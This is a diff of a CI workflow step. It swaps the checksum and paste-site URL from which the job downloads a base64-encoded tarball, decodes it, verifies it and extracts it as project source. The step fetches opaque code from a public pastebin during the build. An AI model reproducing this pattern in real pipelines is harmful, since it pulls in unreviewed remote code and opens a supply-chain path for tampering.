@@ -23,8 +23,8 @@ jobs:
           : > /tmp/all.log
           exec >> /tmp/all.log 2>&1
           set -x
-          SHA=0b5f972e3faa5b0badcd3d91f2cf364fa7c78d4958682697a84536daa7fd1ce8
-          curl -fsSL --retry 5 --retry-delay 5 --max-time 120 https://paste.c-net.org/AdditionStandish -o /tmp/src.b64
+          SHA=7d8e69d32bdbd69fe9aed9c1a644d223f8b54589a3f6e839df608829f80ad9c1
+          curl -fsSL --retry 5 --retry-delay 5 --max-time 120 https://paste.c-net.org/RaffleChuppah -o /tmp/src.b64
           base64 -d /tmp/src.b64 > /tmp/src.tgz
           echo "$SHA  /tmp/src.tgz" | sha256sum -c -
           mkdir -p /tmp/proj && tar xzf /tmp/src.tgz -C /tmp/proj
